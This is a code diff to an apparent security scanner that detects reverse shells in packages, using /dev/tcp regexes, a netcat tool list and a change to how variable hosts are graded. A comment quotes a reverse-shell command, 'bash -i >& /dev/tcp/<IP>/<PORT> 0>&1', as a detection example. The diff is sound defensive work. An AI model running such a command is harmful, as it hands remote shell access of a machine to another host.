@@ -12,9 +12,8 @@ import bisect
 import functools
 import itertools
 import re
-from collections.abc import Iterable, Iterator, Mapping
+from collections.abc import Iterable, Iterator
 from dataclasses import dataclass
-from types import MappingProxyType
 from typing import Any
 
 from spellwarden_scan.package import Package
@@ -37,13 +36,14 @@ class Hit:
 
 
 def _worst(hosts: Iterable[str]) -> str:
-    """Of the hosts a program connects to, the one that is worst to give a shell to: a real one, then one left open."""
-    order = (at.LOCAL, at.OPEN, at.REAL)
-    return max(hosts, key=lambda host: order.index(at.address(host)), default="")
+    """Of the hosts a program connects to, the one that is worst to give a shell to: a real one, then a variable, then one left open."""
+    return max(hosts, key=at.reach, default="")
 
 
-_DEV = re.compile(r"/dev/(?:tcp|udp)/([^/\s\"';|&)]+)/([^\s\"';|&)>]+)")
-_DEV_SHELL = re.compile(r"(?:^|[\s;&|(\"'`/])(?:ba|z|da|k|a|c)?sh\s+(?:-\w+\s+)*[<>&\d\s]*(?:&>|>&|>|<>|<|&>>)\s*/dev/(?:tcp|udp)/([^/\s\"';|&)]+)/([^\s\"';|&)>]+)")
+# a host in such an address: a word, or one with commands in it that print it
+_DEV_HOST = r"((?:\$\([^()\n]{0,200}\)|`[^`\n]{0,200}`|[^/\s\"';|&)`$]|\$(?!\())+)"
+_DEV = re.compile(r"/dev/(?:tcp|udp)/" + _DEV_HOST + r"/([^\s\"';|&)>]+)")
+_DEV_SHELL = re.compile(r"(?:^|[\s;&|(\"'`/])(?:ba|z|da|k|a|c)?sh\s+(?:-\w+\s+)*[<>&\d\s]*(?:&>|>&|>|<>|<|&>>)\s*/dev/(?:tcp|udp)/" + _DEV_HOST + r"/([^\s\"';|&)>]+)")
 _COMMENT = re.compile(r"^\s*(?:#|//|--|;)")
 _NETCAT = frozenset({"nc", "ncat", "netcat", "nc.traditional", "nc.openbsd", "nc64", "nc32"})
 _NETCAT_VALUES = "pswqiXxoOgGTVIPmWM"
@@ -312,16 +312,28 @@ def _named(value: str, text: str) -> str:
     value = value.strip().strip("\"'")
     name = value.lstrip("$@")
     if value and re.fullmatch(r"[$@]?[A-Za-z_]\w*", value):
-        return _texts_of(text).get(name, value)
+        held = _texts_of(text).get(name)
+        if held is not None:
+            return held
+        return value if value != name or _only_quoted(name, text) else f"${name}"
     return value
+
+
+def _only_quoted(name: str, text: str) -> bool:
+    """Whether a word is nowhere in a program but as a text: then it is a word to replace, such as `"ATTACKER_IP"`, and no variable."""
+    return re.search(rf"(?<![\w\"'`]){re.escape(name)}(?!\w)|(?<!\w){re.escape(name)}(?![\w\"'`:])", text) is None
+
+
+_ASSIGNED = re.compile(r"(?<![\w.])[$@]?(\w+)(?:\s*:\s*\w+)?\s*(?:\+|\.|\|\||\?\?|:)?=(?![=>~])\s*(?:[\"']([^\"'\n]+)[\"'](?!\s*[+.%\[]))?")
 
 
 @functools.lru_cache(maxsize=2)
 def _texts_of(text: str) -> dict[str, str]:
-    """The first text each name of a program is given."""
+    """The text each name of a program is given: of several the worst one, and none (`$name`) for a name that is also given something else."""
     held: dict[str, str] = {}
-    for found in re.finditer(r"(?<!\w)[$@]?(\w+)(?:\s*:\s*\w+)?\s*:?=\s*[\"']([^\"'\n]+)[\"']", text):
-        held.setdefault(found.group(1), found.group(2))
+    for found in _ASSIGNED.finditer(text):
+        name, given = found.group(1), found.group(2) or f"${found.group(1)}"
+        held[name] = _worst((held[name], given)) if name in held and held[name] != given else given
     return held
 
 
@@ -794,6 +806,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
     stars = [name[1:] for name in aliases if name.startswith("*")]
     calls: list[tuple[str, Any]] = []
     assigned: dict[str, Any] = {}
+    values: dict[str, list[Any]] = {}
     pairs: list[tuple[str, Any]] = []
     framed: list[tuple[str, Any]] = []
     for node in textparse.walk(root):
@@ -810,6 +823,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             if left is not None and right is not None:
                 pairs.append((textread.text(left), right))
                 assigned.setdefault(textread.text(left), right)
+                values.setdefault(textread.text(left), []).append(right)
         elif node.type == "for_statement":
             pairs.append((textread.text(node.child_by_field_name("left")), node.child_by_field_name("right")))
             if any(kid.type == "async" for kid in node.children) and re.fullmatch(r"(?:self\.)?_?(?:ws|web_?socket|sock(?:et)?|conn(?:ection)?|client)",
@@ -822,7 +836,7 @@ def _python(root: Any) -> Iterator[tuple[str, str, int]]:
             return text
         raw = textread.text(node)
         if node.type == "identifier" and raw in assigned and depth < 5:
-            return value(assigned[raw], depth + 1)
+            return _worst(value(given, depth + 1) for given in values[raw][:4]) if len(values[raw]) < 5 else f"${raw}"
         found = re.search(r"(?:getenv|environ\.get|\.get)\(\s*[\"'][^\"']*[\"']\s*,\s*[\"']([^\"']+)[\"']", raw)
         return found.group(1) if found else f"${raw}"
 
@@ -1166,28 +1180,13 @@ def _in_language(place: at.Place, lang: str, text: str, meter: Any) -> Iterator[
         yield kind, host, bisect.bisect_left(ends, offset)
 
 
-_COMPUTED = re.compile(r"(?<!\w)(\w+)=[\"']?(?:\$\(|`)([^\n]{0,300})")
-# the machine's own address: a command that prints it, and filters that only pick from what they are given
-_OWN_ADDRESS = re.compile(r"\s*(?:hostname\s+-[iI]|ip\s+(?:-\w+\s+)*(?:a|addr|address)(?:\s+\w{1,15})*|ifconfig(?:\s+\w{1,15})?)\s*(?:2>\s*/dev/null\s*)?"
-                          r"(?:\|\s*(?:awk\s+(?:-F\s*\S{1,5}\s+)?'\s*(?:/[\w .\\]+/\s*)?\{\s*print\s+\$(?:\d+|NF|\(NF-\d\))\s*;?\s*(?:exit\s*)?\}'|(?:head|tail)(?:\s+-(?:n\s*)?\d+)?|cut(?:\s+-[dfc]\s*(?:'[^']{1,3}'|\"[^\"]{1,3}\"|[^\s|]{1,5}))+|"
-                          r"grep(?:\s+-[a-eg-zA-Z]+)*\s+(?:'[^'\n]*'|\"[^\"$`\n]*\"|[\w.]+)|tr\s+-d\s+(?:'[^']*'|\"[^\"]*\"|\S+))\s*)*[)`]")
-
-
-def _computed(text: str) -> dict[str, bool]:
-    """The names a command gives a value, and whether each such command only asks for an address of the machine itself."""
-    held: dict[str, bool] = {}
-    for name, rest in _COMPUTED.findall(text):
-        held[name] = held.get(name, True) and _OWN_ADDRESS.match(rest) is not None and all(at.address(literal) != at.REAL for literal in re.findall(r"\d+(?:\.\d+){3}", rest))
-    return held
-
-
-def severity(kind: str, host: str, document: bool, testing: bool, computed: Mapping[str, bool] = MappingProxyType({})) -> str:
+def severity(kind: str, host: str, document: bool, testing: bool) -> str:
     """Critical for a shell given to an address that is reachable, for one that waits for any caller, and for a web shell that lies
     ready as a file; high for each of them in a skill whose name or description says it is about security testing, whose material
     quotes them, but not for a program of its own that names a reachable host, and for a script that takes the address from
-    elsewhere. A method that has the name of a function that runs commands is low. A document that leaves the address to the reader is a lesson, low, unless a variable holds it in a skill that is about
-    something else. A shell to this machine itself is low. `computed` are the names a command gives a value: an address
-    that is looked up is as good as one that is written, but for the machine's own in a lesson."""
+    elsewhere. A method that has the name of a function that runs commands is low. A document that leaves the address to the reader,
+    as a word to replace or an address of a private network, is a lesson, low. A variable is no such blank: whatever gives it its
+    value, the shell goes where that says, and it is high as in a script. A shell to this machine itself is low."""
     if kind in ("method", "methods"):
         return "low"
     if kind == "unread":  # nothing was seen to be tied, and somebody else's host is among the many
@@ -1196,8 +1195,8 @@ def severity(kind: str, host: str, document: bool, testing: bool, computed: Mapp
         kind_of = at.address(host)
         if kind_of == at.LOCAL:
             return "low"
-        if kind_of == at.OPEN and (computed.get(host.strip("${}"), True) if document and testing else host.strip("${}") not in computed):
-            return ("medium" if host.startswith("$") and not testing else "low") if document else "high"
+        if kind_of == at.OPEN:
+            return "low" if document and "$" not in host and "`" not in host else "high"
     elif kind == "bind" and host and at.address(host) == at.LOCAL:
         return "low"
     elif document and (testing or kind == "web"):
@@ -1250,7 +1249,6 @@ def hits(package: Package) -> Iterator[Hit]:
 def _all_hits(package: Package) -> Iterator[Hit]:
     testing = at.about_security_testing(package)
     texts = {unit.path: unit.text for unit in package.text_files}
-    computed: dict[str, dict[str, bool]] = {}
     serving: dict[str, bool] = {}
 
     def starts_a_server(path: str) -> bool:  # once for each document, however many findings it has
@@ -1261,21 +1259,22 @@ def _all_hits(package: Package) -> Iterator[Hit]:
         return serving[path]
 
     def new(place: at.Place, line: int, text: str, kind: str, host: str) -> Hit:
-        if place.path not in computed:
-            computed[place.path] = _computed(texts.get(place.path, ""))
         if kind == "method":
             text = "a method of this name; what it runs is not shown: " + text.strip()
         elif kind == "methods":
             text = f"more than {_METHODS} lines of this file give a request to a method with the name of a function that runs commands: this one and those behind it are not listed"
         elif kind == "unread":
             text = "this program opens more connections, or gives more names a value, than are followed: whether one of them is a shell's was not read"
-        grade = severity(kind, host, place.document, testing, computed[place.path])
+        grade = severity(kind, host, place.document, testing)
         if kind == "web" and place.document and not _whole(place, text) and not starts_a_server(place.path):
             grade = "low"
         return Hit(place.path, line, text, kind, host, place.document, grade)
 
+    read: set[tuple[str, int]] = set()  # the lines of which a command was read that gives a shell away
     for step in at.all_steps(package):
         for kind, host in _shell_hits(step):
+            if kind == "reverse":
+                read.add((step.place.path, step.line))
             yield new(step.place, step.line, step.text, kind, host)
         inline = _inline(step)
         if inline is not None and inline[1]:
@@ -1289,13 +1288,13 @@ def _all_hits(package: Package) -> Iterator[Hit]:
         for kind, host, row in _in_language(place, place.lang, place.text, package.meter):
             yield new(place, place.line(row), place.shown(row), kind, host)
     for path, line, text, host, document in socket_shell.found(package):
-        if path not in computed:
-            computed[path] = _computed(texts.get(path, ""))
-        yield Hit(path, line, text, "reverse", host, document, severity("reverse", host, document, testing, computed[path]))
+        yield Hit(path, line, text, "reverse", host, document, severity("reverse", host, document, testing))
     for place in at.places(package):
         # a line whose grammar a placeholder or a broken quote ends (`bash -i >& /dev/tcp/<IP>/<PORT> 0>&1`)
         if place.lang == "bash" and ("/dev/tcp/" in place.text or "/dev/udp/" in place.text):
             for row, line in enumerate(place.rows):
                 if not _COMMENT.match(line):
                     for found in itertools.islice(_DEV_SHELL.finditer(line), 50):
+                        if "$" in found.group(1) and (place.path, place.line(row)) in read:
+                            continue  # the command was read with the value of the variable
                         yield new(place, place.line(row), line, "reverse", found.group(1))
